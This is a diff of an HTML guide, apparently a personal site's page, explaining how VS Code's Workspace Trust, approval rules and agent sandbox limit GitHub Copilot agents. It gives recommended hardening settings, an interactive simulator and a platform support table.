@@ -3,8 +3,8 @@
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
-<title>VS Code agent guardrails</title>
-<meta name="description" content="Which VS Code safeguards stop an AI agent? Pick an action and settings and see what Workspace Trust, approval and the sandbox do.">
+<title>VS Code agent guardrails for GitHub Copilot</title>
+<meta name="description" content="See when VS Code asks before a Copilot action, what the sandbox can block and how to check your settings. Try seven simulated actions.">
 <link rel="preconnect" href="https://fonts.googleapis.com">
 <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
 <link rel="stylesheet" href="https://fonts.googleapis.com/css2?family=Archivo:wdth,wght@75..125,600..800&family=IBM+Plex+Mono:wght@400;500;600&family=Public+Sans:ital,wght@0,400;0,600;1,400&display=swap">
@@ -31,7 +31,6 @@ body{margin:0;background:var(--bg);color:var(--ink);font:1rem/1.55 var(--body);-
 .page{max-width:1120px;margin:0 auto;padding:0 max(16px,env(safe-area-inset-right,0px)) 64px max(16px,env(safe-area-inset-left,0px))}
 a{color:inherit;text-decoration-color:var(--red);text-decoration-thickness:1.5px;text-underline-offset:3px}
 a:hover{color:var(--red)}
-a:focus-visible,button:focus-visible{outline:2px solid var(--red);outline-offset:3px}
 h1,h2,h3{font-family:var(--display);text-wrap:balance;margin:0}
 h1{font-size:clamp(2.2rem,6.4vw,4.4rem);font-weight:800;font-stretch:88%;line-height:.98;letter-spacing:-0.02em}
 h2{font-size:clamp(1.35rem,2.4vw,1.7rem);font-weight:750;line-height:1.1;letter-spacing:-0.012em}
@@ -45,73 +44,79 @@ code,.mono{font-family:var(--mono);font-size:.9em;overflow-wrap:anywhere}
 .hero .lede{margin-top:20px;font-size:clamp(1.05rem,1.7vw,1.25rem)}
 section{padding:clamp(32px,5vw,56px) 0;border-bottom:1px solid var(--line)}
 .ph{margin-bottom:22px}
-.ph .lbl{margin-bottom:6px}
+[hidden]{display:none!important}
+nav{display:flex;flex-wrap:wrap;gap:10px 24px;margin-top:24px;font-size:.95rem}
+.hero .lbl{margin-bottom:16px}
+.protections{display:grid;grid-template-columns:repeat(3,minmax(0,1fr));gap:24px}
+.protections > div{border-top:1px solid var(--ink);padding-top:14px}
+.protections h3{font-size:1.2rem;margin-bottom:6px}
+.src{font-size:.89rem;color:var(--muted);margin-top:16px}
+#baseline{display:flex;flex-wrap:wrap;align-items:baseline;gap:6px 12px}
+#baseline h3{font-size:.94rem}
+summary{cursor:pointer;width:fit-content;text-decoration:underline;text-decoration-color:var(--red);text-underline-offset:3px}
+summary:hover{color:var(--red)}
+details{margin-top:8px}
+details p{margin-top:10px}
+pre{padding:16px;background:var(--hover);white-space:pre-wrap;overflow-wrap:anywhere;font:1rem/1.6 var(--mono);border-left:2px solid var(--muted)}
+:focus-visible{outline:2px solid var(--red);outline-offset:3px}
 
-/* two questions */
-.two{display:grid;grid-template-columns:1fr 1fr;border-top:1px solid var(--rule)}
-.two > div{padding:18px 20px 4px 0}
-.two > div + div{border-left:1px solid var(--line);padding-left:20px}
-.two .q{font:700 clamp(1.15rem,2.2vw,1.5rem)/1.2 var(--display);margin:8px 0 10px}
-.src{font-size:.82rem;color:var(--muted)}
-@media (max-width:640px){.two{grid-template-columns:1fr}.two > div + div{border-left:0;border-top:1px solid var(--line);padding-left:0}}
-
-/* simulator */
-.sim{display:grid;grid-template-columns:minmax(0,5fr) minmax(0,7fr);gap:clamp(24px,4vw,56px);align-items:start}
-@media (max-width:860px){.sim{grid-template-columns:1fr}}
+/* The result stays in view while the reader changes a setting. */
+.scope,.evidence{font-size:.9rem;color:var(--muted)}
+.scope{margin-bottom:20px}
+.verdict{position:sticky;top:0;z-index:1;background:var(--bg);display:grid;grid-template-columns:auto minmax(0,1fr) auto;gap:20px;align-items:center;border-top:3px solid var(--ink);border-bottom:1px solid var(--ink);padding:14px 0}
+.result-label{font:600 .78rem/1.4 var(--mono);text-transform:uppercase;letter-spacing:.05em}
+#bot{display:block;font-size:1rem;margin-bottom:2px}
+.verdict .big{font:800 clamp(1.26rem,2.4vw,1.8rem)/1.1 var(--display);letter-spacing:-.015em}
+.verdict.stop :is(.big,#bot),.gate.stop .state{color:var(--red)}
+.verdict .after{margin-top:4px;color:var(--muted);font-size:.95rem}
+.evidence-tag{font:600 .8rem/1.3 var(--mono);text-transform:lowercase}
+#result-tag{display:block}
+#decide{font:inherit;font-weight:600;padding:8px 12px;background:var(--ink);color:var(--bg);border:0;cursor:pointer}
+.sim{display:grid;grid-template-columns:repeat(2,minmax(0,1fr));gap:clamp(24px,5vw,56px);align-items:start;padding:24px 0}
 fieldset{border:0;margin:0;padding:0;min-width:0}
-fieldset[disabled]{opacity:.38}
-legend{padding:0;margin-bottom:6px}
-.set{display:block;width:fit-content;margin:-2px 0 6px;font:.74rem/1.3 var(--mono);color:var(--muted);overflow-wrap:anywhere}
-.grp{padding:14px 0;border-top:1px solid var(--line)}
-.grp:first-child{border-top:1px solid var(--rule)}
-.acts label{display:flex;gap:10px;align-items:baseline;padding:7px 8px;margin:0 -8px;cursor:pointer}
-.acts label:hover{background:var(--hover)}
-.acts input,.opts input{position:absolute;opacity:0;pointer-events:none}
-.acts .what{font-size:.9rem;color:var(--muted);display:block}
-.acts .cmd{font:500 .9rem/1.35 var(--mono);overflow-wrap:anywhere}
-.acts .dot{flex:none;width:11px;height:11px;border:1.5px solid var(--ink);transform:translateY(1px)}
-.acts input:checked + .dot{background:var(--ink)}
-.acts input:focus-visible + .dot,.opts input:focus-visible + span{outline:2px solid var(--red);outline-offset:3px}
-.opts{display:flex;flex-wrap:wrap;gap:4px 18px}
-.opts label{cursor:pointer}
-.opts span{display:inline-block;padding:3px 0;border-bottom:3px solid transparent;color:var(--muted)}
-.opts label:hover span{color:var(--ink)}
-.opts input:checked + span{color:var(--ink);font-weight:600;border-bottom-color:var(--ink)}
-.presets{display:flex;flex-wrap:wrap;gap:6px 18px;padding-top:14px;border-top:1px solid var(--rule)}
-.presets button{font:inherit;color:inherit;background:none;border:0;padding:0;cursor:pointer;text-decoration:underline;text-decoration-color:var(--red);text-decoration-thickness:1.5px;text-underline-offset:3px}
+legend{padding:0 10px 0 0}
+legend code{text-transform:none;letter-spacing:0}
+.set{display:block;width:fit-content;margin:2px 0 4px;font:.8rem/1.5 var(--mono);color:var(--muted);overflow-wrap:anywhere}
+.grp{padding:8px 0 16px;border-top:1px solid var(--line)}
+.sim label{display:flex;align-items:baseline;gap:10px;cursor:pointer;padding:7px 6px;margin:0 -6px}
+.sim input{flex:none;align-self:flex-start;margin:5px 0 0;accent-color:var(--ink);cursor:pointer;width:16px;height:16px}
+.sim label:hover,.acts label:has(:checked){background:var(--hover)}
+.sim label:has(:focus-visible){outline:2px solid var(--red);outline-offset:2px}
+.sim input:checked+span{font-weight:600}
+.acts .cmd{font:400 .84rem/1.5 var(--mono);overflow-wrap:anywhere;color:var(--muted);display:block}
+.opts{display:flex;flex-wrap:wrap;gap:0 18px}
+.presets{display:flex;flex-wrap:wrap;gap:4px 16px;padding-bottom:20px}
+.presets .lbl{flex-basis:100%}
+.presets button{font:inherit;font-size:.9rem;color:inherit;background:none;border:0;padding:4px 0;cursor:pointer;text-decoration:underline;text-decoration-color:var(--red);text-underline-offset:3px;text-align:left}
 .presets button:hover{color:var(--red)}
-
-.course{position:relative}
-.verdict{border-top:3px solid var(--rule);border-bottom:1px solid var(--rule);padding:16px 0 18px;margin-bottom:6px;min-height:7.2rem}
-.verdict .big{font:800 clamp(1.5rem,3.4vw,2.3rem)/1.05 var(--display);font-stretch:88%;letter-spacing:-0.015em}
-.verdict.stop .big{color:var(--red)}
-.verdict .after{margin-top:8px;color:var(--muted)}
-ol.gates{list-style:none;margin:0;padding:0;position:relative}
-ol.gates::before{content:"";position:absolute;left:35px;top:0;bottom:0;border-left:1.5px dashed var(--line)}
-.gate{display:grid;grid-template-columns:72px minmax(0,1fr);padding:18px 0;border-bottom:1px solid var(--line);transition:opacity .25s}
-.gate:last-child{border-bottom:0}
-.gate .body{grid-column:2}
-.gate.wait .state{color:var(--muted)}
-.gate .state{font:600 .72rem/1.3 var(--mono);letter-spacing:.08em;text-transform:uppercase;margin:3px 0 6px}
-.gate.stop .state{color:var(--red)}
-.gate.ask .state::before{content:"? "}
-.gate.stop .state::before{content:"× "}
-.gate.pass .state::before{content:"→ "}
-.gate blockquote{margin:10px 0 0;padding:0 0 0 12px;border-left:2px solid var(--line);font-size:.86rem;color:var(--muted);overflow-wrap:anywhere}
-.gate.stop blockquote{border-left-color:var(--red)}
-.gate blockquote + blockquote{margin-top:8px}
-.bot{position:absolute;left:0;top:0;width:72px;text-align:center;font:600 .82rem/1 var(--mono);background:var(--bg);padding:5px 0;z-index:1;transform:translateY(20px);white-space:nowrap}
-@media (prefers-reduced-motion:no-preference){.bot{transition:transform .38s cubic-bezier(.3,.7,.2,1)}}
-.bot.stop{color:var(--red)}
-.scope{margin-bottom:14px;font-size:.88rem;color:var(--muted)}
-.evidence-tag{font:600 .72rem/1.3 var(--mono)}
-
-/* lists */
-.rows{border-top:1px solid var(--rule)}
-.row{display:grid;grid-template-columns:minmax(0,4fr) minmax(0,7fr);gap:8px 32px;padding:16px 0;border-bottom:1px solid var(--line)}
-.row blockquote{margin:0;font-size:.9rem;color:var(--muted);overflow-wrap:anywhere}
-.row blockquote + blockquote{margin-top:8px}
-@media (max-width:700px){.row{grid-template-columns:1fr}}
+.decision{border-color:var(--ink)}
+.decision legend{font-weight:600}
+.decision .opts{gap:10px}
+.decision label{border:1px solid var(--muted);padding:8px 12px;margin:0}
+.decision label:has(:checked){border-color:var(--ink);background:var(--hatch)}
+.gates{list-style:none;margin:0;padding:0}
+.gates,.rows{border-top:1px solid var(--rule)}
+.gate,.row{display:grid;grid-template-columns:minmax(0,4fr) minmax(0,7fr);gap:8px 32px;padding:16px 0;border-bottom:1px solid var(--line)}
+.gate h3{line-height:1.5}
+.gate .state{font:600 .77rem/1.4 var(--mono);letter-spacing:.06em;text-transform:uppercase;margin:3px 0 6px}
+.gate.wait .out{font-size:.94rem;color:var(--muted)}
+blockquote{margin:10px 0 0;padding-left:12px;border-left:2px solid var(--line);overflow-wrap:anywhere}
+#plat .evidence{margin-top:12px}
+@media (max-width:760px){
+  .protections,.sim,.gate,.row{grid-template-columns:minmax(0,1fr)}
+  .sim{gap:0}
+  .verdict{grid-template-columns:minmax(0,1fr) auto;gap:4px 10px;padding:10px 0}
+  .result-label{grid-column:1/-1;font-size:.72rem}
+  #bot,#result-tag{display:inline}
+  .verdict .after{font-size:.86rem;line-height:1.36}
+  .set{font-size:.76rem}
+}
+@media (max-height:420px){
+  .verdict{padding:6px 0}
+  .verdict .big{font-size:1.08rem}
+  .verdict .after{font-size:.81rem}
+}
+@media print{.verdict{position:static}}
 .tbl{overflow-x:auto}
 table{border-collapse:collapse;width:100%;font-size:.93rem}
 th,td{text-align:left;vertical-align:top;padding:9px 16px 9px 0;border-bottom:1px solid var(--line)}
@@ -126,7 +131,6 @@ ul.srcs li{padding:4px 0;break-inside:avoid}
 footer{padding-top:28px;font-size:.88rem;color:var(--muted)}
 .ai-note{display:grid;grid-template-columns:auto minmax(0,1fr);gap:4px 14px;margin-bottom:22px}
 .ai-note b{color:var(--ink)}
-.sr{position:absolute;width:1px;height:1px;overflow:hidden;clip-path:inset(50%)}
 /* section links */
 h2 a.sec-link,h3 a.sec-link{color:inherit;text-decoration:none;font:inherit;letter-spacing:inherit;text-transform:inherit}
 h2 a.sec-link::after,h3 a.sec-link::after{content:"#";margin-left:.45em;font-weight:400;opacity:0;transition:opacity .12s}
@@ -135,78 +139,131 @@ a.sec-link:focus-visible{outline:2px solid currentColor;outline-offset:3px;borde
 @media (hover:none){h2 a.sec-link::after,h3 a.sec-link::after{opacity:.35}}
 @media print{h2 a.sec-link::after,h3 a.sec-link::after{display:none}}
 :is(section,article,h2,h3)[id]{scroll-margin-top:24px}
+.simulation :is(.gate h3,fieldset,input,summary,button,a){scroll-margin-top:calc(var(--verdict-height,10rem) + 16px)}
 </style>
 </head>
 <body>
 <div class="page">
-  <div class="top"><a href="index.html">Kim Syversen</a><span>Current as of <time datetime="2026-11-28">28 Nov 2026</time></span></div>
+  <div class="top"><a href="index.html">Kim Syversen</a><span>Current as of <time datetime="2026-12-12">12 Dec 2026</time></span></div>
 
   <header class="hero">
-    <h1>Which VS Code safeguards stop an AI agent?</h1>
-    <p class="lede">In VS Code editor chat with the Copilot harness, Workspace Trust controls whether agents are enabled in the workspace. Approval rules determine when you are asked to let a tool run. The agent sandbox limits access to files and network destinations for the operations it covers.</p>
-    <p class="src" style="margin-top:12px">Out of scope: the Local, Claude and Codex harnesses, Autopilot, organization-managed policies, saved approvals, and domain allowlists or local-network sandbox rules.</p>
+    <p class="lbl">VS Code 1.150 · Copilot in editor chat</p>
+    <h1>Can a VS Code agent delete files or send them elsewhere?</h1>
+    <p class="lede">Yes. Even with the sandbox on, a command can delete project files. By default, sandboxed commands can also send data over the network.</p>
+    <nav aria-label="Guide"><a href="#recommended-starting-settings">Recommended settings</a><a href="#course">Try the simulator</a><a href="#not-a-fence">What remains exposed</a><a href="#platforms">Platform support</a><a href="#sources">Sources</a></nav>
   </header>
 
+  <main>
   <section id="two-questions">
-    <div class="ph"><h2 id="h-two-questions"><a class="sec-link" href="#h-two-questions">Approval and sandboxing</a></h2></div>
-    <div class="two">
-      <div>
-        <p class="lbl">Approval</p>
-        <p class="q">&ldquo;Can this action run without asking for confirmation?&rdquo;</p>
-        <p>A one-time approval covers the current request. A saved approval can cover later requests within its scope.</p>
-      </div>
-      <div>
-        <p class="lbl">Sandbox</p>
-        <p class="q">&ldquo;Which resources can this covered process access when it runs?&rdquo;</p>
-        <p>Approving a command leaves its sandbox restrictions in place. If a sandboxed operation needs to retry outside the sandbox, that retry requires a separate approval.</p>
-      </div>
+    <div class="ph"><h2 id="h-two-questions"><a class="sec-link" href="#h-two-questions">What protects you?</a></h2></div>
+    <div class="protections">
+      <div><h3 id="workspace-trust"><a class="sec-link" href="#workspace-trust">Workspace Trust</a></h3>
+        <p>Can the agent work here? <a href="https://code.visualstudio.com/docs/editing/workspaces/workspace-trust#_ai-agents">Restricted Mode</a> disables agents in this workspace.</p></div>
+      <div><h3 id="approval"><a class="sec-link" href="#approval">Approval</a></h3>
+        <p>Will VS Code ask first? Even with <a href="https://code.visualstudio.com/docs/agents/run/approvals#_permission-levels">Manual permissions</a>, the runtime or a rule can approve an action automatically.</p></div>
+      <div><h3 id="sandbox"><a class="sec-link" href="#sandbox">Sandbox</a></h3>
+        <p>What can the process reach? The <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_understand-the-sandbox-boundary">sandbox</a> limits file and network access for terminal commands and their child processes. Approving a command leaves those limits in place.</p></div>
     </div>
-    <p class="src" style="margin-top:14px">See <a href="https://code.visualstudio.com/docs/agents/concepts/trust-and-safety#_agent-sandboxing">Trust and safety for AI agents</a> and <a href="https://code.visualstudio.com/docs/agents/run/approvals#_sandbox-agent-commands">Sandbox agent commands</a>.</p>
+  </section>
+
+  <section id="recommended-starting-settings">
+    <div class="ph"><h2 id="h-recommended-starting-settings"><a class="sec-link" href="#h-recommended-starting-settings">Recommended starting settings</a></h2></div>
+    <ol class="base">
+      <li><div><strong>Review the project before trusting it.</strong> Start in Restricted Mode. Check tasks, hooks and Model Context Protocol (MCP) server commands. If you must run unfamiliar code, use a disposable, isolated machine without personal credentials or shared files.
+        <details><summary>When to use a Dev Container</summary>
+          <p>Use one for a project you trust after reviewing its <a href="https://code.visualstudio.com/docs/devcontainers/containers#_trusting-your-workspace">container configuration</a>, startup commands, mounts and network access. The Dev Containers extension can <a href="https://code.visualstudio.com/remote/advancedcontainers/sharing-git-credentials">share Git credentials and forward your SSH agent</a>. Check what the container can reach before running code.</p>
+        </details></div></li>
+      <li><div><strong>Choose Manual permissions.</strong> Prefer one-time approvals. Avoid <strong>Allow all</strong> when you need to review actions. Keep the default <a href="https://code.visualstudio.com/docs/agents/run/review-code-edits#_require-approval-before-sensitive-edits">sensitive-file rules</a>. Limit tools and credentials to the task.</div></li>
+      <li><div><strong>Turn on sandboxing and block outbound access.</strong> On <a href="#platforms">supported macOS, Linux or WSL2</a>, disable requests to run outside the sandbox. Use an isolated machine if sandboxing is unavailable or experimental.
+        <details id="settings-example"><summary>VS Code User settings for new Copilot sessions</summary>
+          <p>Merge these values into <code>settings.json</code>. Keep other properties of <code>chat.defaultConfiguration</code> that you need.</p>
+          <pre><code>{
+  "chat.defaultConfiguration": {
+    "approvals": "manual"
+  },
+  "chat.tools.global.autoApprove": false,
+  "chat.agent.sandbox.enabled": "on",
+  "chat.agent.sandbox.network.allowNetwork": false,
+  "chat.agent.sandbox.network.allowLocalNetwork": false,
+  "chat.agent.sandbox.allowUnsandboxedCommands": false,
+  "chat.agent.sandbox.fileSystem.allowDevToolAccess": false,
+  "chat.agent.sandbox.credentials.authenticategit": false,
+  "chat.agent.sandbox.credentials.authenticategh": false
+}</code></pre>
+          <p>This setup can interrupt downloads, builds and authenticated Git operations. Grant only the <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_configure-file-system-access">paths</a>, <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_configure-network-access">destinations</a> and <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_control-git-credentials">credentials</a> the task needs.</p>
+        </details></div></li>
+      <li><div><strong>Verify the active session.</strong> Start a new Copilot session and run <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_inspect-the-effective-sandbox-policy"><code>/sandbox policy</code></a>. Check the execution machine, sandbox state, allowed paths and network rules. In an existing session, check <strong>Sandboxing for terminal</strong> in the permissions picker.</div></li>
+      <li><div><strong>Review the diff before running builds, tests or merging.</strong> <a href="https://code.visualstudio.com/docs/agents/run/review-code-edits#_review-pending-edits-with-the-working-set">Pending edits</a> are already on disk.</div></li>
+    </ol>
+    <div id="baseline" class="src"><h3 id="h-baseline"><a class="sec-link" href="#h-baseline">Microsoft guidance</a></h3>
+      <a href="https://code.visualstudio.com/docs/agents/run/security#_recommended-security-baseline">Six-step security baseline</a> · <a href="https://code.visualstudio.com/docs/agents/reference/ai-settings">AI settings reference</a>
+    </div>
   </section>
 
   <section id="course">
-    <div class="ph"><h2 id="h-course"><a class="sec-link" href="#h-course">Try it: pick an action and settings, see what happens</a></h2></div>
-    <p class="scope">This simulator runs no commands or tools. It assumes built-in tools on supported local macOS or Linux with Bash, the project as the working directory, and default approval, sandbox path and network rules except where modeled. For blocked commands, it models a one-time request to run outside the sandbox. VS Code can also <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_choose-the-scope-of-a-path-approval">offer access to a specific path</a> so a command can retry inside the sandbox.</p>
-    <p class="scope">In a trusted workspace, the MCP example assumes Copilot starts a local stdio server from the project’s <code>.mcp.json</code> under the selected sandbox setting, with <code>chat.agent.sandbox.mcpServers</code> at its default. Startup is separate from tool approval. Server connectivity and <a href="https://code.visualstudio.com/docs/agents/run/manage-mcp-servers#_sandbox-mcp-servers">per-server sandboxing</a> are outside this example.</p>
-    <div class="sim">
-      <form id="ctl" autocomplete="off">
-        <fieldset class="grp acts" id="f-act"><legend class="lbl">Action the agent tries</legend></fieldset>
-        <fieldset class="grp"><legend class="lbl">Workspace</legend><div class="opts" data-k="trust"></div></fieldset>
-        <fieldset class="grp" id="f-level"><legend class="lbl">Permission level</legend><div class="opts" data-k="level"></div></fieldset>
-        <fieldset class="grp" id="f-judge"><legend class="lbl">The AI reviewer&rsquo;s answer (Assisted only)</legend><div class="opts" data-k="judge"></div></fieldset>
-        <fieldset class="grp" id="f-env"><legend class="lbl">Rule for <span class="mono" style="text-transform:none;letter-spacing:0">.env</span> edits</legend><div class="opts" data-k="env"></div></fieldset>
-        <fieldset class="grp" id="f-sandbox"><legend class="lbl">Sandbox</legend><div class="opts" data-k="sandbox"></div></fieldset>
-        <fieldset class="grp" id="f-net"><legend class="lbl">Sandbox outbound network</legend><div class="opts" data-k="net"></div></fieldset>
-        <fieldset class="grp" id="f-esc"><legend class="lbl">Requests to run outside the sandbox</legend><div class="opts" data-k="esc"></div></fieldset>
-        <fieldset class="grp" id="f-answer"><legend class="lbl">Your answer to the tool request</legend><div class="opts" data-k="answer"></div></fieldset>
-        <fieldset class="grp" id="f-retry"><legend class="lbl">Your answer to the outside-sandbox request</legend><div class="opts" data-k="retry"></div></fieldset>
-        <div class="presets" id="presets"></div>
-      </form>
+    <div class="ph"><h2 id="h-course"><a class="sec-link" href="#h-course">Try the simulator</a></h2></div>
+    <p>This simulation runs no commands or tools. It covers the Copilot harness in VS Code editor chat.</p>
+    <details class="scope"><summary>Assumptions and limits</summary>
+      <p>The examples use the default rules unless a setting is changed. They assume a supported local macOS or Linux machine with Bash and the standard Copilot tools. The project is the working directory. The examples exclude saved approvals, organization policies, domain lists, local network exceptions, Autopilot and other harnesses.</p>
+      <p>For a blocked command, the example models a one-time request to run outside the sandbox when permitted. VS Code can also offer <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_choose-the-scope-of-a-path-approval">access to a specific path</a> for a retry inside the sandbox.</p>
+      <p>In a trusted workspace, Copilot starts the example local MCP server from <code>.mcp.json</code> over standard input and output. It uses the default <code>chat.agent.sandbox.mcpServers</code> setting and needs a direct outbound connection to create the issue. <a href="https://code.visualstudio.com/docs/agents/run/manage-mcp-servers#_sandbox-mcp-servers">Per-server sandboxing</a> is separate.</p>
+    </details>
 
-      <div class="course">
-        <div class="verdict" id="verdict" aria-live="polite"><p class="big" id="v-big"></p><p class="after" id="v-after"></p></div>
-        <div style="position:relative">
-          <span class="bot" id="bot" aria-hidden="true">[•_•]</span>
-          <ol class="gates" id="gates">
-            <li class="gate" data-g="trust"><div class="body"><h3 id="gate-trust"><a class="sec-link" href="#gate-trust">1. Is the workspace trusted?</a></h3><div class="out"></div></div></li>
-            <li class="gate" data-g="approval"><div class="body"><h3 id="gate-approval"><a class="sec-link" href="#gate-approval">2. Does the tool call need your approval?</a></h3><div class="out"></div></div></li>
-            <li class="gate" data-g="sandbox"><div class="body"><h3 id="gate-sandbox"><a class="sec-link" href="#gate-sandbox">3. What access does the sandbox allow?</a></h3><div class="out"></div></div></li>
-            <li class="gate" data-g="review"><div class="body"><h3 id="gate-review"><a class="sec-link" href="#gate-review">4. Can you undo it?</a></h3><div class="out"></div></div></li>
-          </ol>
-        </div>
+    <noscript>Enable JavaScript to simulate actions and see the evidence for each step.</noscript>
+    <div class="simulation" hidden>
+      <div class="verdict" id="verdict" role="status" aria-atomic="true">
+        <div class="result-label"><span id="bot" aria-hidden="true">[•_•]</span> Simulation <a class="evidence-tag" id="result-tag" href="#h-tag-key" hidden>inference</a></div>
+        <div><p class="big" id="v-big"></p><p class="after" id="v-after"></p></div>
+        <button type="button" id="decide" hidden>Decide</button>
       </div>
+      <form class="sim" id="ctl" autocomplete="off">
+        <div>
+          <fieldset class="grp acts" id="f-act"><legend class="lbl">Action</legend></fieldset>
+          <fieldset class="grp"><legend class="lbl">Workspace</legend><div class="opts" data-k="trust"></div></fieldset>
+        </div>
+        <div>
+          <div class="presets" id="presets"></div>
+          <fieldset class="grp" id="f-level"><legend class="lbl">Permission level</legend><div class="opts" data-k="level"></div></fieldset>
+          <fieldset class="grp" id="f-judge"><legend class="lbl">Simulated AI review</legend><div class="opts" data-k="judge"></div></fieldset>
+          <fieldset class="grp" id="f-env"><legend class="lbl">Rule for <code>.env</code> edits</legend><div class="opts" data-k="env"></div></fieldset>
+          <fieldset class="grp" id="f-sandbox"><legend class="lbl">Sandbox</legend><div class="opts" data-k="sandbox"></div></fieldset>
+          <fieldset class="grp" id="f-net"><legend class="lbl">Sandbox outbound network</legend><div class="opts" data-k="net"></div></fieldset>
+          <fieldset class="grp" id="f-esc"><legend class="lbl">Requests to run outside the sandbox</legend><div class="opts" data-k="esc"></div></fieldset>
+          <fieldset class="grp decision" tabindex="-1" id="f-answer"><legend>Allow this tool call?</legend><div class="opts" data-k="answer"></div></fieldset>
+          <fieldset class="grp decision" tabindex="-1" id="f-retry"><legend>Allow a retry outside the sandbox?</legend><div class="opts" data-k="retry"></div></fieldset>
+        </div>
+      </form>
+      <ol class="gates" id="gates">
+        <li class="gate" data-g="trust"><h3 id="gate-trust"><a class="sec-link" href="#gate-trust">1. Is the workspace trusted?</a></h3><div class="out"></div></li>
+        <li class="gate" data-g="approval"><h3 id="gate-approval"><a class="sec-link" href="#gate-approval">2. Who approves the tool call?</a></h3><div class="out"></div></li>
+        <li class="gate" data-g="sandbox"><h3 id="gate-sandbox"><a class="sec-link" href="#gate-sandbox">3. What can the tool reach?</a></h3><div class="out"></div></li>
+        <li class="gate" data-g="review"><h3 id="gate-review"><a class="sec-link" href="#gate-review">4. Can you undo it?</a></h3><div class="out"></div></li>
+      </ol>
     </div>
   </section>
 
   <section id="not-a-fence">
-    <div class="ph"><h2 id="h-not-a-fence"><a class="sec-link" href="#h-not-a-fence">What these safeguards do not protect against</a></h2></div>
-    <div class="rows" id="holes"></div>
+    <div class="ph"><h2 id="h-not-a-fence"><a class="sec-link" href="#h-not-a-fence">What remains exposed?</a></h2></div>
+    <div class="rows" id="holes">
+      <div class="row"><strong>Files</strong><div data-evidence="cwd sensrules worktree">
+        <p>Sensitive-file rules do not prevent reads or catch every terminal write. A Git worktree keeps edits separate while commands retain their access to files and the network.</p>
+      </div></div>
+      <div class="row"><strong>Network</strong><div data-evidence="runtime sandboxauto netopen sessbypass">
+        <p>With Manual permissions, the runtime can approve a sandboxed command before checking terminal rules. If outbound access is open, even a file transfer can proceed without a prompt. A session-wide exception removes sandbox limits for later commands.</p>
+      </div></div>
+      <div class="row"><strong>Credentials</strong><div data-evidence="devtool creds">
+        <p>Default developer-tool access can expose registry tokens in caches and configuration. Sandboxed processes can also use your account for HTTPS Git and GitHub CLI operations by default.</p>
+      </div></div>
+      <div class="row"><strong>External tools and services</strong><div data-evidence="ext mcpbroad mcp manual noundo">
+        <p>Extensions can ignore Restricted Mode. Once you trust a project, workspace MCP servers can start without another trust prompt, even after configuration changes. Approval for a tool call is separate. Undo cannot retract data sent to a service.</p>
+      </div></div>
+    </div>
   </section>
 
   <section id="platforms">
-    <div class="ph"><h2 id="h-platforms"><a class="sec-link" href="#h-platforms">Which systems support the sandbox</a></h2></div>
+    <div class="ph"><h2 id="h-platforms"><a class="sec-link" href="#h-platforms">Which systems support the sandbox?</a></h2></div>
     <div class="tbl"><table>
-      <thead><tr><th>System</th><th>Needs</th></tr></thead>
+      <thead><tr><th scope="col">System</th><th scope="col">Requirements</th></tr></thead>
       <tbody>
         <tr><td>macOS</td><td>macOS 15 or later</td></tr>
         <tr><td>Linux and WSL2</td><td>glibc, <code>bubblewrap</code> 0.5.0+, <code>slirp4netns</code>, util-linux 2.35+, compatible <code>iptables</code> tools, unprivileged user and network namespaces, and read/write access to <code>/dev/net/tun</code></td></tr>
@@ -214,50 +271,24 @@ a.sec-link:focus-visible{outline:2px solid currentColor;outline-offset:3px;borde
         <tr><td>musl-based Linux (including Alpine) and WSL1</td><td>Not supported</td></tr>
       </tbody>
     </table></div>
-    <p class="src" style="margin-top:14px">Sources: <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_check-platform-availability">Check platform availability</a> and <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_install-missing-sandbox-dependencies">Install missing sandbox dependencies</a> and <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_configure-network-access">Configure network access</a>.</p>
-    <div class="rows" id="plat" style="margin-top:22px;border-top:0"></div>
-  </section>
-
-  <section id="recommended-starting-settings">
-    <div class="ph"><h2 id="h-recommended-starting-settings"><a class="sec-link" href="#h-recommended-starting-settings">Recommended starting settings</a></h2></div>
-    <ol class="base">
-      <li><span>Keep <code>Manual</code> permissions (<code>chat.defaultConfiguration</code>) as the default. Avoid <code>Allow all</code> on repositories you have not reviewed, and avoid saving broad or session-wide approvals.</span></li>
-      <li><span>On macOS 15+ and supported Linux or WSL2, turn on the sandbox (<code>chat.agent.sandbox.enabled</code>), block outbound network access (<code>chat.agent.sandbox.network.allowNetwork: false</code>), and disallow outside-sandbox requests (<code>chat.agent.sandbox.allowUnsandboxedCommands: false</code>) unless a task needs them. Do not turn on the sandbox while leaving outbound network open, because sandboxed terminal commands are auto-approved.</span></li>
-      <li><span>Keep default sensitive-file rules (<code>chat.tools.edits.autoApprove</code>) enabled, and do not rely on them to block reads or terminal writes.</span></li>
-      <li><span>Limit credentials available to the session. Turn off default HTTPS Git and GitHub CLI credential access in the sandbox when the task does not need them, and keep secrets and registry tokens out of the workspace and toolchain caches where possible.</span></li>
-      <li><span>On Windows (where the sandbox is experimental), unsupported Linux distributions, or untrusted repositories, run the session inside a VM, Dev Container or throwaway remote machine instead of relying on the agent sandbox.</span></li>
-      <li><span>Review diffs before running builds, tests or merging, because pending edits are already saved to disk.</span></li>
-    </ol>
-  </section>
-
-  <section id="baseline">
-    <div class="ph"><h2 id="h-baseline"><a class="sec-link" href="#h-baseline">Six steps the VS Code docs recommend</a></h2></div>
-    <ol class="base">
-      <li><span>Review a project before trusting it.</span></li>
-      <li><span>Confirm the session&rsquo;s workspace and execution environment.</span></li>
-      <li><span>Choose an appropriate permission level.</span></li>
-      <li><span>Restrict command access and verify it. Run <a href="https://code.visualstudio.com/docs/agents/run/agent-sandboxing#_inspect-the-effective-sandbox-policy"><code>/sandbox policy</code></a> to check the execution machine and effective restrictions.</span></li>
-      <li><span>Limit tools and credentials to the task.</span></li>
-      <li><span>Review changes before integrating them.</span></li>
-    </ol>
